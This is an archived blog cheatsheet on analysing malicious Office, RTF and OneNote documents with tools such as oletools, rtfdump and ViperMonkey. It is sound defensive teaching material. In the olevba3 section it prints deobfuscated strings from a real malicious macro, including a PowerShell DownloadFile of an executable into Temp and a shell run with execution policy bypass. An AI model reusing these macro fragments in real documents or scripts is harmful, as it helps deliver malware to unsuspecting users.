@@ -1,0 +1,923 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#0E0B1D">
+  <meta name="description" content="Cheatsheet: Malicious Document Analysis">
+  <title>Cheatsheet: Malicious Document Analysis | 0xFF</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&amp;family=Plus+Jakarta+Sans:wght@400;500;600;700;800&amp;display=swap" rel="stylesheet">
+  <link rel="icon" type="image/png" sizes="32x32" href="/favicon.png">
+  <link rel="stylesheet" href="/styles.css">
+</head>
+<body id="top">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header wrap">
+    <a class="brand" href="/"><img class="brand-logo" src="/logo.png" width="40" height="40" alt=""> Fareed Fauzi</a>
+    <nav aria-label="Main navigation">
+      <a href="/#posts">Posts</a>
+      <a href="/archive.html">Archive</a>
+      <a href="/about.html">About</a>
+      <a href="/#projects">Projects</a>
+      <a class="profile-link" href="https://github.com/fareedfauzi">GitHub <span aria-hidden="true">↗</span></a>
+    </nav>
+  </header>
+
+  <main id="main" class="wrap reading">
+    <article class="reading-content">
+      <a class="back-link" href="/archive.html"><span aria-hidden="true">←</span> Archive</a>
+      <header class="article-header">
+        <p class="post-meta"><time datetime="2024-04-20">Apr 20, 2024</time> <span aria-hidden="true">·</span> Malware</p>
+        <h1>Cheatsheet: Malicious Document Analysis</h1>
+      </header>
+      <p class="migration-note">This archive copy contains selected sections of the original article.</p>
+      <div class="prose"><h1 id="general">General</h1>
+
+<h2 id="what-to-look-for-in-maldoc-analysis">What to look for in Maldoc analysis?</h2>
+
+<ul>
+<li>URLs to download second payload such as fileless commands or executable</li>
+<li>Commands such as Powershell, Javascript, wscript, etc</li>
+<li>Filenames such as what it is downloaded and where it been downloaded</li>
+<li>Embedded file signatures such as PE header with MZ magic bytes</li>
+<li>Encoded file or commands</li>
+</ul>
+
+<h2 id="labs-os">Lab's OS</h2>
+
+<ul>
+<li>Use Windows VM to emulate the maldoc</li>
+<li>Use REMNUX to analyze the maldoc in depth</li>
+</ul>
+
+<h1 id="onenote-analysis">OneNote Analysis</h1>
+
+<p>Download the OneNoteAnalyzer from the release page in <a href="https://github.com/knight0x07/OneNoteAnalyzer/releases/tag/OneNoteAnalyzer" rel="noopener noreferrer">GitHub</a>.</p>
+
+<p>Run <code>OneNoteAnalyzer.exe --file malware.one</code> then it will extract the malicious script from the OneNote file.</p>
+
+<pre><code>D:\OneNoteAnalyzer&gt;OneNoteAnalyzer.exe --file "AgreementCancelation_395076(Feb08).one"
+
+________                 _______          __            _____                .__
+\_____  \   ____   ____  \      \   _____/  |_  ____   /  _  \   ____ _____  |  | ___.__.________ ___________
+ /   |   \ /    \_/ __ \ /   |   \ /  _ \   __\/ __ \ /  /_\  \ /    \\__  \ |  |&lt;   |  |\___   // __ \_  __ \
+/    |    \   |  \  ___//    |    (  &lt;_&gt; )  | \  ___//    |    \   |  \/ __ \|  |_\___  | /    /\  ___/|  | \/
+\_______  /___|  /\___  &gt;____|__  /\____/|__|  \___  &gt;____|__  /___|  (____  /____/ ____|/_____ \\___  &gt;__|
+        \/     \/     \/        \/                 \/        \/     \/     \/     \/           \/    \/
+                                        Author: @knight0x07
+
+
+[+] OneNote Document Path: AgreementCancelation_395076(Feb08).one
+[+] OneNote Document File Format: OneNote2010
+[+] Extracting Attachments from OneNote Document
+
+      -&gt; Extracted OneNote Document Attachments:
+
+             -&gt; Extracted Actual Attachment Path: Z:\build\one | FileName: Open.cmd | Size: 1426
+
+      -&gt; OneNote Document Attachments Extraction Path: \AgreementCancelation_395076(Feb08)_content\OneNoteAttachments
+
+[+] Extracting Page MetaData from OneNote Document
+
+       -&gt; Page Count: 1
+       -&gt; Page MetaData:
+
+
+       ---------------------------------------------
+
+             -&gt; Title:
+             -&gt; Author: admin
+             -&gt; CreationTime: 8/2/2023 8:54:29 AM
+             -&gt; LastModifiedTime: 8/2/2023 2:04:43 PM
+
+       ---------------------------------------------
+
+
+[+] Extracting Images from OneNote Document
+
+      -&gt; Extracted OneNote Document Images:
+
+             -&gt; Extracted Image FileName: 1_?????????? ???????.png | HyperLinkURL: Null
+             -&gt; Extracted Image FileName: 2_?????????? ???????.png | HyperLinkURL: Null
+
+      -&gt; Image Extraction Path: \AgreementCancelation_395076(Feb08)_content\OneNoteImages
+
+[+] Extracting Text from OneNote Document
+
+      -&gt; Extracted OneNote Document Text:
+
+             -&gt; Page:  | Extraction Path: \AgreementCancelation_395076(Feb08)_content\OneNoteText\1_.txt
+
+[+] Extracting HyperLinks from OneNote Document
+
+      -&gt; Extracted OneNote Document HyperLinks:  (Note: Text might contain hyperlink if no overlay)
+
+             -&gt; Page:
+
+                 -&gt; Text:
+                 -&gt; Text:
+
+      -&gt; HyperLink Extraction Path: \AgreementCancelation_395076(Feb08)_content\OneNoteHyperLinks\onenote_hyperlinks.txt
+
+[+] Converting OneNote Document to Image
+
+         -&gt; Saved Path: \AgreementCancelation_395076(Feb08)_content\ConvertImage_AgreementCancelation_395076(Feb08).png
+</code></pre>
+
+<p>Reviewing the extract files, such as <code>OneNoteAttachments</code> folder... shows the batch file that contains a malicious payload.</p>
+
+<h1 id="ms-msdt-scheme-aka-follina-exploit">MS-MSDT scheme aka Follina Exploit</h1>
+
+<p>A sample shared by nao_sec that abusing ms-msdt to execute code. Refer <a href="https://mobile.twitter.com/nao_sec/status/1530196847679401984" rel="noopener noreferrer">here</a>.</p>
+
+<p>Unzipping the documents, and navigate to <code>maldoc-name\word\_rels\document.xml.rels</code> will reveal the HTML URL which will execute their payload.</p>
+
+<p><img loading="lazy" src="https://user-images.githubusercontent.com/56353946/183518431-b8201056-19c3-4286-970f-67f51c3f8d93.png" alt="image"></p>
+
+<h1 id="rtf-exploit">RTF Exploit</h1>
+
+<p>RTF often comes with exploits targetting Microsoft Word vulnerabilities. Always look for embedded objects and anomalous content in the RTF.</p>
+
+<p>Be prepared to locate, extract and analyze shellcode.
+- Emulate using scdbg OR
+- Execute using jmp2it OR
+- Convert to executable and debug the executable using x32dbg
+   - Find the start offset of the shellcode
+- Behavioral analysis</p>
+
+<p>RTF exploit list:
+ - CVE-2018-8570
+ - CVE-2018-0802
+ - CVE-2017-11882
+ - CVE-2017-0199
+ - CVE-2015-1641
+ - CVE-2014-1761
+ - CVE-2012-0158</p>
+
+<h2 id="rtfobj">rtfobj</h2>
+
+<p>Use <strong>rtfobj</strong> to inspect and extract embedded objects from RTF files.</p>
+
+<pre><code>remnux@remnux:~/Desktop$ rtfobj malicious.rtf
+rtfobj 0.55 on Python 3.6.9 - http://decalage.info/python/oletools
+THIS IS WORK IN PROGRESS - Check updates regularly!
+Please report any issue at https://github.com/decalage2/oletools/issues
+
+===============================================================================
+File: 'malicious.rtf' - size: 401748 bytes
+---+----------+---------------------------------------------------------------
+id |index     |OLE Object
+---+----------+---------------------------------------------------------------
+0  |0001076Ah |format_id: 2 (Embedded)
+   |          |class name: b'Package'
+   |          |data size: 159944
+   |          |OLE Package object:
+   |          |Filename: '8.t'
+   |          |Source path: 'C:\\Aaa\\tmp\\8.t'
+   |          |Temp path = 'C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\8.t'
+   |          |MD5 = '9bffe424e9b7be9e1461a3218923e110'
+---+----------+---------------------------------------------------------------
+1  |0005E98Ah |format_id: 2 (Embedded)
+   |          |class name: b'Equation.2\x00\x124Vx\x90\x124VxvT2'
+   |          |data size: 6436
+   |          |MD5 = 'a09e82c26f94f3a9297377120503a678'
+---+----------+---------------------------------------------------------------
+2  |0005E970h |Not a well-formed OLE object
+---+----------+---------------------------------------------------------------
+</code></pre>
+
+<p>To dump specific OLE Object:</p>
+
+<pre><code>remnux@remnux:~/Desktop$ rtfobj malicious.rtf -s 2
+rtfobj 0.55 on Python 3.6.9 - http://decalage.info/python/oletools
+THIS IS WORK IN PROGRESS - Check updates regularly!
+Please report any issue at https://github.com/decalage2/oletools/issues
+
+
+===============================================================================
+File: 'malicious.rtf' - size: 401748 bytes
+---+----------+---------------------------------------------------------------
+id |index     |OLE Object
+---+----------+---------------------------------------------------------------
+0  |0001076Ah |format_id: 2 (Embedded)
+   |          |class name: b'Package'
+   |          |data size: 159944
+   |          |OLE Package object:
+   |          |Filename: '8.t'
+   |          |Source path: 'C:\\Aaa\\tmp\\8.t'
+   |          |Temp path = 'C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\8.t'
+   |          |MD5 = '9bffe424e9b7be9e1461a3218923e110'
+---+----------+---------------------------------------------------------------
+1  |0005E98Ah |format_id: 2 (Embedded)
+   |          |class name: b'Equation.2\x00\x124Vx\x90\x124VxvT2'
+   |          |data size: 6436
+   |          |MD5 = 'a09e82c26f94f3a9297377120503a678'
+---+----------+---------------------------------------------------------------
+2  |0005E970h |Not a well-formed OLE object
+---+----------+---------------------------------------------------------------
+Saving raw data in object #0:
+  saving object to file malicious.rtf_object_0005E970.raw
+  md5 a3540560cf9b92c3bc4aa0ed52767b
+</code></pre>
+
+<h2 id="rtfdumppy">rtfdump.py</h2>
+
+<p>Alternatively, use rtfdump.py to analyze RTF. Below command list groups and structure of RTF.</p>
+
+<pre><code>remnux@remnux:~/Desktop$ rtfdump.py mal.rtf
+    1 Level  1        c=  124 p=00000000 l=  401423 h=  349186;  319968 b=       0   u=    5079 \rtf1
+    2  Level  2       c=  115 p=000000b7 l=    8126 h=     950;      20 b=       0   u=    1383 \fonttbl
+    3   Level  3      c=    1 p=000000c0 l=      82 h=      23;      20 b=       0   u=      11 \f0
+    4    Level  4     c=    0 p=000000e2 l=      31 h=      20;      20 b=       0   u=       0 \*\panose
+    5   Level  3      c=    1 p=00000113 l=      72 h=      22;      20 b=       0   u=       4 \f1
+&lt;---snip---&gt;
+  330  Level  2       c=    0 p=0000fab5 l=    3226 h=    3184;     252 b=       0 O u=       0 \*\datastore
+      Name: 'Msxml2.SAXXMLReader.6.0\x00' Size: 1536 md5: 07ea196e1a0674f7ce220b6ae8c61cb7 magic: d0cf11e0
+  331  Level  2       c=    2 p=00010750 l=  320007 h=  319968;  319968 b=       0 O u=       0 \object
+      Name: 'Package\x00' Size: 159944 md5: 64081623857787fa13f24d59991d76f5 magic: 0200382e
+  332   Level  3      c=    0 p=0001075f l=  319980 h=  319968;  319968 b=       0 O u=       0 \*\objdata
+      Name: 'Package\x00' Size: 159944 md5: 64081623857787fa13f24d59991d76f5 magic: 0200382e
+  333   Level  3      c=    0 p=0005e94c l=      10 h=       0;       0 b=       0   u=       0 \result
+  334  Level  2       c=    1 p=0005e958 l=   14006 h=   13415;   13407 b=       0   u=       1 \object
+  335   Level  3      c=    1 p=0005e967 l=   13979 h=   13415;   13407 b=       0   u=       0 \objdata
+  336    Level  4     c=    1 p=0005e97f l=   13954 h=   13407;   13407 b=       0   u=       0 \*\objdata
+  337     Level  5    c=    0 p=0005e98b l=     534 h=     279;     279 b=       0   u=       0 \ods0000000000000000000000000000000000000000000010034533010342038422221556620832358404453773117665770487510150778730755613138068475808657687162582054482186656468762876881030061344325218221648318281400000000000000000000000000000000000000000000000000000000
+  338 Remainder       c=    0 p=00062010 l=     324 h=       0;       0 b=       0   u=     324
+      Only NULL bytes = 324
+</code></pre>
+
+<p>To reduce the output but filtering for the entries that potentially contain the embedded objects, we can use-f O.</p>
+
+<pre><code>remnux@remnux:~/Desktop$ rtfdump.py mal.rtf -f O
+  330  Level  2       c=    0 p=0000fab5 l=    3226 h=    3184;     252 b=       0 O u=       0 \*\datastore
+      Name: 'Msxml2.SAXXMLReader.6.0\x00' Size: 1536 md5: 07ea196e1a0674f7ce220b6ae8c61cb7 magic: d0cf11e0
+  331  Level  2       c=    2 p=00010750 l=  320007 h=  319968;  319968 b=       0 O u=       0 \object
+      Name: 'Package\x00' Size: 159944 md5: 64081623857787fa13f24d59991d76f5 magic: 0200382e
+  332   Level  3      c=    0 p=0001075f l=  319980 h=  319968;  319968 b=       0 O u=       0 \*\objdata
+      Name: 'Package\x00' Size: 159944 md5: 64081623857787fa13f24d59991d76f5 magic: 0200382e
+</code></pre>
+
+<p>To dump specific group:</p>
+
+<pre><code>rtfdump.py mal.rtf -s 330 -H -d &gt; output.bin
+</code></pre>
+
+<p>If you're likely encountring RoyalRoad RTF, picture below show Royal Road exploit kit version pattern:</p>
+
+<p><img loading="lazy" src="https://nao-sec.org/assets/2020-01-30/version.png" alt="enter image description here">
+Source: <a href="https://nao-sec.org/2020/01/an-overhead-view-of-the-royal-road.html" rel="noopener noreferrer">An Overhead View of the Royal Road | @nao_sec (nao-sec.org)</a></p>
+
+<p>Also, we can use YARA rules made by NaoSec for RoyalRoad:
+<a href="https://github.com/nao-sec/yara_rules" rel="noopener noreferrer">RoyalRoad YARA rules</a></p>
+
+<h1 id="rtf-template-injection">RTF template injection</h1>
+
+<p>Search for control word <code>\*\template</code>. Most attacker will serve the RTF template in this control word. For example:</p>
+
+<p><img loading="lazy" src="https://user-images.githubusercontent.com/56353946/123367279-442fb300-d5ac-11eb-9794-bb39c8ac0232.png" alt="image"></p>
+
+<h1 id="cve-2021-40444">CVE 2021 40444</h1>
+
+<p>Initial assesment is to check <code>\word\_rels\document.xml.rels</code></p>
+
+<h1 id="docx-template-injection">DOCX Template injection</h1>
+
+<p>Reside in <code>word/_rels/settings.xml.rels</code> </p>
+
+<h1 id="macro-attack">Macro attack</h1>
+
+<h2 id="interesting-vba-functionscode">Interesting VBA Functions/Code</h2>
+
+<ol>
+<li><code>AutoOpen()</code></li>
+<li><code>AutoExec()</code></li>
+<li><code>AutoClose()</code></li>
+<li><code>Chr()</code></li>
+<li><code>Shell()</code></li>
+<li><code>Private Declare Function WINAPIFUNC Lib DLLNAME</code></li>
+</ol>
+
+<h2 id="oleid">oleid</h2>
+
+<p>Oleid are use to analyze characteristics of the document.</p>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ oleid baddoc.doc
+oleid 0.54 - http://decalage.info/oletools
+THIS IS WORK IN PROGRESS - Check updates regularly!
+Please report any issue at https://github.com/decalage2/oletools/issues
+
+Filename: baddoc.doc
+ Indicator                      Value
+ OLE format                     True
+ Has SummaryInformation stream  True
+ Application name               b'Microsoft Office Word'
+ Encrypted                      False
+ Word Document                  True
+ VBA Macros                     True
+ Excel Workbook                 False
+ PowerPoint Presentation        False
+ Visio Drawing                  False
+ ObjectPool                     False
+ Flash objects                  0
+</code></pre>
+
+<h2 id="oletimes">oletimes</h2>
+
+<p>Determine the times of modification and creation time of stream in document</p>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ oletimes baddoc.doc
+oletimes 0.54 - http://decalage.info/python/oletools
+THIS IS WORK IN PROGRESS - Check updates regularly!
+Please report any issue at https://github.com/decalage2/oletools/issues
+===============================================================================
+FILE: baddoc.doc
+
++----------------------------+---------------------+---------------------+
+| Stream/Storage name        | Modification Time   | Creation Time       |
++----------------------------+---------------------+---------------------+
+| Root                       | 2015-02-10 15:27:52 | None                |
+| '\x01CompObj'              | None                | None                |
+| '\x05DocumentSummaryInform | None                | None                |
+| ation'                     |                     |                     |
+| '\x05SummaryInformation'   | None                | None                |
+| '1Table'                   | None                | None                |
+| 'Macros'                   | 2015-02-10 15:27:52 | 2015-02-10 15:27:52 |
+| 'Macros/PROJECT'           | None                | None                |
+| 'Macros/PROJECTwm'         | None                | None                |
+| 'Macros/UserForm1'         | 2015-02-10 15:27:52 | 2015-02-10 15:27:52 |
+| 'Macros/UserForm1/\x01Comp | None                | None                |
+| Obj'                       |                     |                     |
+| 'Macros/UserForm1/\x03VBFr | None                | None                |
+| ame'                       |                     |                     |
+| 'Macros/UserForm1/f'       | None                | None                |
+| 'Macros/UserForm1/o'       | None                | None                |
+| 'Macros/VBA'               | 2015-02-10 15:27:52 | 2015-02-10 15:27:52 |
+| 'Macros/VBA/ThisDocument'  | None                | None                |
+| 'Macros/VBA/UserForm1'     | None                | None                |
+| 'Macros/VBA/_VBA_PROJECT'  | None                | None                |
+| 'Macros/VBA/dir'           | None                | None                |
+| 'WordDocument'             | None                | None                |
++----------------------------+---------------------+---------------------+
+</code></pre>
+
+<h2 id="oledump">oledump</h2>
+
+<p>Use <strong>oledump</strong> to analyze and extract OLE files</p>
+
+<p><code>oledump.py filename.doc</code> = Generally analyze streams that contain macro</p>
+
+<pre><code>remnux@remnux:~/Desktop$ oledump.py macro-sample.xls
+1:       107 '\x01CompObj'
+2:       244 '\x05DocumentSummaryInformation'
+3:       200 '\x05SummaryInformation'
+4:     14882 'Workbook'
+5:       740 '_VBA_PROJECT_CUR/PROJECT'
+6:       182 '_VBA_PROJECT_CUR/PROJECTwm'
+7:        97 '_VBA_PROJECT_CUR/UserForm1/\x01CompObj'
+8:       293 '_VBA_PROJECT_CUR/UserForm1/\x03VBFrame'
+9:       187 '_VBA_PROJECT_CUR/UserForm1/f'
+10:    443812 '_VBA_PROJECT_CUR/UserForm1/o'
+11: M    2423 '_VBA_PROJECT_CUR/VBA/Module1'
+12: M    3251 '_VBA_PROJECT_CUR/VBA/Module2'
+13: m     977 '_VBA_PROJECT_CUR/VBA/Sheet1'
+14: m     977 '_VBA_PROJECT_CUR/VBA/Sheet2'
+15: m     977 '_VBA_PROJECT_CUR/VBA/Sheet3'
+16: M    1275 '_VBA_PROJECT_CUR/VBA/ThisWorkbook'
+17: M    1907 '_VBA_PROJECT_CUR/VBA/UserForm1'
+18:      4402 '_VBA_PROJECT_CUR/VBA/_VBA_PROJECT'
+19:       926 '_VBA_PROJECT_CUR/VBA/dir'
+</code></pre>
+
+<p><code>oledump.py filename.xls -s 11 -v</code> = Extract macro for the stream 11 for example</p>
+
+<pre><code>remnux@remnux:~/Desktop$ oledump.py macro-sample.xls -s 16 -v
+Attribute VB_Name = "ThisWorkbook"
+Attribute VB_Base = "0{00020819-0000-0000-C000-000000000046}"
+Attribute VB_GlobalNameSpace = False
+Attribute VB_Creatable = False
+Attribute VB_PredeclaredId = True
+Attribute VB_Exposed = True
+Attribute VB_TemplateDerived = False
+Attribute VB_Customizable = True
+Private Sub Workbook_Open()
+  Call userAldiLoadr
+  Sheet3.Visible = xlSheetVisible
+ Sheet3.Copy
+ End Sub
+</code></pre>
+
+<h2 id="olevba3">olevba3</h2>
+
+<p>Use <strong>olevba3</strong> to parse OLE and OpenXML files such as MS Office documents (e.g. Word, Excel), to extract VBA Macro code in clear text, deobfuscate and analyze malicious macros</p>
+
+<h3 id="general-scanning">General scanning</h3>
+
+<pre><code>remnux@remnux:~/Desktop$ olevba3 macro-sample.xls
+olevba 0.55.1 on Python 3.6.9 - http://decalage.info/python/oletools
+===============================================================================
+FILE: macro-sample.xls
+Type: OLE
+-------------------------------------------------------------------------------
+VBA MACRO ThisWorkbook.cls
+in file: macro-sample.xls - OLE stream: '_VBA_PROJECT_CUR/VBA/ThisWorkbook'
+- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - -
+Private Sub Workbook_Open()
+  Call userAldiLoadr
+  Sheet3.Visible = xlSheetVisible
+ Sheet3.Copy
+ End Sub
+&lt;---snip---&gt;
++----------+--------------------+---------------------------------------------+
+|Type      |Keyword             |Description                                  |
++----------+--------------------+---------------------------------------------+
+|AutoExec  |Workbook_Open       |Runs when the Excel Workbook is opened       |
+|AutoExec  |TextBox1_Change     |Runs when the file is opened and ActiveX     |
+|          |                    |objects trigger events                       |
+|Suspicious|Environ             |May read system environment variables        |
+|Suspicious|Open                |May open a file                              |
+|Suspicious|Write               |May write to a file (if combined with Open)  |
+|Suspicious|Put                 |May write to a file (if combined with Open)  |
+|Suspicious|Binary              |May read or write a binary file (if combined |
+|          |                    |with Open)                                   |
+|Suspicious|Shell               |May run an executable file or a system       |
+|          |                    |command                                      |
+|Suspicious|vbNormalNoFocus     |May run an executable file or a system       |
+|          |                    |command                                      |
+|Suspicious|Call                |May call a DLL using Excel 4 Macros (XLM/XLF)|
+|Suspicious|MkDir               |May create a directory                       |
+|Suspicious|CreateObject        |May create an OLE object                     |
+|Suspicious|Shell.Application   |May run an application (if combined with     |
+|          |                    |CreateObject)                                |
+|Suspicious|Hex Strings         |Hex-encoded strings were detected, may be    |
+|          |                    |used to obfuscate strings (option --decode to|
+|          |                    |see all)                                     |
++----------+--------------------+---------------------------------------------+
+</code></pre>
+
+<h3 id="extract-vba">Extract VBA</h3>
+
+<pre><code>nux@siftworkstation: ~/Work
+$ olevba3 -c baddoc.doc &gt; out.vba
+</code></pre>
+
+<h3 id="deobfuscate-strings">Deobfuscate strings</h3>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ olevba3 --deobf baddoc.doc
+olevba 0.56.1 on Python 3.8.10 - http://decalage.info/python/oletools
+===============================================================================
+FILE: baddoc.doc
+Type: OLE
+-------------------------------------------------------------------------------
+VBA MACRO ThisDocument.cls
+in file: baddoc.doc - OLE stream: 'Macros/VBA/ThisDocument'
+- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - -
+Sub Auto_Open()
+    h
+End Sub
+&lt;--snip--&gt;
++----------+--------------------+---------------------------------------------+
+|Type      |Keyword             |Description                                  |
++----------+--------------------+---------------------------------------------+
+|AutoExec  |AutoOpen            |Runs when the Word document is opened        |
+|AutoExec  |Auto_Open           |Runs when the Excel Workbook is opened       |
+|AutoExec  |Workbook_Open       |Runs when the Excel Workbook is opened       |
+|Suspicious|Environ             |May read system environment variables        |
+|Suspicious|Open                |May open a file                              |
+|Suspicious|Write               |May write to a file (if combined with Open)  |
+|Suspicious|Output              |May write to a file (if combined with Open)  |
+|Suspicious|Print #             |May write to a file (if combined with Open)  |
+|Suspicious|Kill                |May delete a file                            |
+|Suspicious|Shell               |May run an executable file or a system       |
+|          |                    |command                                      |
+&lt;---snip---&gt;
+|VBA string|$down.DownloadFile($|"$d" + "o" &amp; Chr(Asc("w")) + "n" &amp; "." &amp;     |
+|          |url,$file);         |Chr(68) &amp; "ow" &amp; "nloa" &amp; "dFi" &amp; "le($u" &amp;  |
+|          |                    |"rl,$" &amp; "file);"                            |
+|VBA string|\AppData\Local\Temp\|"\AppData\Local\Temp\" + "444.e" &amp;           |
+|          |444.exe';           |Chr(Asc("x")) + "e" &amp; "';"                   |
+|VBA string|'+'.'+'v'+'bs';     |Chr(39) + Chr(43) + Chr(39) + "." + Chr(39) +|
+|          |                    |Chr(43) + Chr(39) + "v" + Chr(39) + Chr(43) +|
+|          |                    |Chr(39) + "bs" + Chr(39) + ";"               |
+|VBA string|$batFilePath =      |"$b" + "a" + "tFilePath = 'c:\Users\"        |
+|          |'c:\Users\          |                                             |
+|VBA string|'+'.'+'b'+'at';     |Chr(39) + Chr(43) + Chr(39) + "." + Chr(39) +|
+|          |                    |Chr(43) + Chr(39) + "b" + Chr(39) + Chr(43) +|
+|          |                    |Chr(39) + "at" + Chr(39) + ";"               |
+|VBA string|$psFilePath =       |"$p" + "sFilePath = 'c:\Users\"              |
+|          |'c:\Users\          |                                             |
+|VBA string|'+'.'+'p'+'s1';     |Chr(39) + Chr(43) + Chr(39) + "." + Chr(39) +|
+|          |                    |Chr(43) + Chr(39) + "p" + Chr(39) + Chr(43) +|
+|          |                    |Chr(39) + "s1" + Chr(39) + ";"               |
+|VBA string|cmd.exe /c          |"c" &amp; Chr(109) &amp; "d.e" &amp; Chr(120) &amp; "e /c    |
+|          |'c:\Users\          |'c:\Users\"                                  |
+|          |ect("""&amp;S"          |&amp; "re" &amp; "at" &amp; "eO" &amp; "b" &amp; "je" &amp; "ct(" &amp;  |
+|          |                    |Chr(34) &amp; Chr(34) &amp; Chr(34) &amp; "&amp;" &amp; "S" &amp;    |
+|          |                    |Chr(34)                                      |
+|VBA string|&amp;"cripting.FileSyste|("&amp;") &amp; Chr(34) &amp; "cr" &amp; "ipt" &amp; "ing.F" &amp;   |
+|          |mObject")           |"ileS" &amp; "ystem" &amp; "Ob" &amp; "ject" &amp; Chr(34) &amp; |
+|          |                    |")"                                          |
+|VBA string|currentFile =       |"cur" + "rent" + Chr(Asc("F")) + "ile = " &amp;  |
+|          |"C:\Users\          |Chr(34) &amp; "C:\" &amp; Chr(Asc("U")) &amp; "sers\"    |
+|VBA string|\AppData\Local\Temp\|"\AppData\Local\Temp" + "\"                  |
+|VBA string|"&amp;"."&amp;"p"&amp;"s1"      |Chr(34) + "&amp;" + Chr(34) + "." + Chr(34) + "&amp;"|
+|          |                    |+ Chr(34) + "p" + Chr(34) + "&amp;" + Chr(34) +  |
+|          |                    |"s1" + Chr(34)                               |
+|VBA string|Set objShell =      |"" &amp; Chr(83) &amp; "et " &amp; Chr(111) &amp; "bj" &amp;     |
+|          |                    |Chr(83) &amp; "he" + Chr(Asc("l")) +             |
+|          |                    |Chr(Asc("l")) + " = "                        |
+|VBA string|reateObject("Wscript|"reate" &amp; Chr(79) &amp; Chr(98) &amp; "ject(" &amp;      |
+|          |.shell")            |Chr(34) &amp; "W" &amp; Chr(115) &amp; "cript." &amp;        |
+|          |                    |Chr(115) &amp; "hell" &amp; Chr(34) &amp; ")" + ""       |
+|VBA string|objShell.Run        |"" &amp; Chr(111) &amp; "bj" &amp; Chr(83) &amp; "hell" &amp;    |
+|          |"powerS"+"hell.exe  |Chr(46) &amp; Chr(82) &amp; "un " &amp; Chr(34) &amp; "p" &amp;  |
+|          |-noexit             |Chr(111) &amp; "wer" &amp; Chr(83) + Chr(34) + "+" + |
+|          |-ExecutionPolicy    |Chr(34) &amp; "hell.e" &amp; Chr(120) &amp; "e -n" &amp;     |
+|          |bypass -noprofile   |Chr(111) &amp; "exit -Exe" &amp; "cutionP" &amp; Chr(111)|
+|          |-file " &amp;           |&amp; "licy" &amp; " byp" &amp; "ass -n" &amp; Chr(111) &amp;    |
+|          |currentFile,0,true  |"pr" &amp; Chr(111) &amp; "file -file " &amp; Chr(34) &amp; "|
+|          |                    |&amp; currentFile,0,true"                        |
+|VBA string|ping 1.1.2.2 -n 2   |"ping 1.1.2.2 -n" &amp; " 2"                     |
+|VBA string|set Var1="."        |"set Var1=" + Chr(34) + "." + Chr(34)        |
+|VBA string|set Var2="v"        |"set Var2=" + Chr(34) + "v" + Chr(34)        |
+|VBA string|set Var3="bs"       |"set Var3=" + Chr(34) + "bs" + Chr(34)       |
+|VBA string|set Var4="c:\Users\ |"set Var4=" + Chr(34) &amp; "c:\Users\"          |
+|VBA string|cscript.exe %Var4%%V|"c" &amp; "sc" &amp; "ri" &amp; "pt" &amp; Chr(46) + Chr(101)|
+|          |ar1%%Var2%%Var3%    |&amp; Chr(120) &amp; "e " &amp; "%Var4%" +               |
+|          |                    |"%Var1%%Var2%%Var3%"                         |
++----------+--------------------+---------------------------------------------+
+</code></pre>
+
+<h3 id="auto-decode-the-obfuscated-vba">Auto decode the obfuscated VBA</h3>
+
+<pre><code>remnux@siftworkstation: ~/Work
+$ olevba3 --deobf --reveal baddoc.doc
+</code></pre>
+
+<h2 id="mraptor">mraptor</h2>
+
+<p><strong>mraptor</strong> is a tool designed to detect most malicious VBA Macros using generic heuristics.</p>
+
+<pre><code>remnux@remnux:~/Desktop$ mraptor -m macro-sample.xls
+MacroRaptor 0.55 - http://decalage.info/python/oletools
+This is work in progress, please report issues at https://github.com/decalage2/oletools/issues
+----------+-----+----+--------------------------------------------------------
+Result    |Flags|Type|File
+----------+-----+----+--------------------------------------------------------
+SUSPICIOUS|AWX  |OLE:|macro-sample.xls
+          |     |    |Matches: ['Workbook_Open', 'MkDir', 'CreateObject']
+
+Flags: A=AutoExec, W=Write, X=Execute
+Exit code: 20 - SUSPICIOUS
+</code></pre>
+
+<h2 id="vipermonkey">ViperMonkey</h2>
+
+<p>Use <strong>ViperMonkey</strong> to emulate the VBA. Vmonkey is a VBA Emulation engine written in Python, designed to analyze and deobfuscate malicious VBA Macros contained in Microsoft Office files.</p>
+
+<pre><code>remnux@remnux:~/Desktop$ vmonkey macro-sample.xls
+ ____ __  _____
+| |  / (_)___  ___  _____/  |/  /___  ____  / /_____  __  __
+| | / / / __ \/ _ \/ ___/ /|_/ / __ \/ __ \/ //_/ _ \/ / / /
+| |/ / / /_/ /  __/ /  / /  / / /_/ / / / / ,&lt; /  __/ /_/ /
+|___/_/ .___/\___/_/  /_/  /_/\____/_/ /_/_/|_|\___/\__, /
+ /_/   /____/
+vmonkey 0.08 - https://github.com/decalage2/ViperMonkey
+THIS IS WORK IN PROGRESS - Check updates regularly!
+Please report any issue at https://github.com/decalage2/ViperMonkey/issues
+
+===============================================================================
+FILE: macro-sample.xls
+INFO Starting emulation...
+INFO Emulating an Office (VBA) file.
+INFO Reading document metadata...
+Traceback (most recent call last):
+  File "/opt/vipermonkey/src/vipermonkey/vipermonkey/export_all_excel_sheets.py", line 15, in &lt;module&gt;
+from unotools import Socket, connect
+ModuleNotFoundError: No module named 'unotools'
+ERRORRunning export_all_excel_sheets.py failed. Command '['python3', '/opt/vipermonkey/src/vipermonkey/vipermonkey/export_all_excel_sheets.py', '/tmp/tmp_excel_file_3189461446']' returned non-zero exit status 1
+INFO Saving dropped analysis artifacts in .//macro-sample.xls_artifacts/
+INFO Parsing VB...
+Error: [Errno 2] No such file or directory: ''.
+-------------------------------------------------------------------------------
+VBA MACRO ThisWorkbook.cls
+in file:  - OLE stream: u'_VBA_PROJECT_CUR/VBA/ThisWorkbook'
+- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - -
+-------------------------------------------------------------------------------
+VBA CODE (with long lines collapsed):
+Private Sub Workbook_Open()
+  Call userAldiLoadr
+  Sheet3.Visible = xlSheetVisible
+ Sheet3.Copy
+ End Sub
+
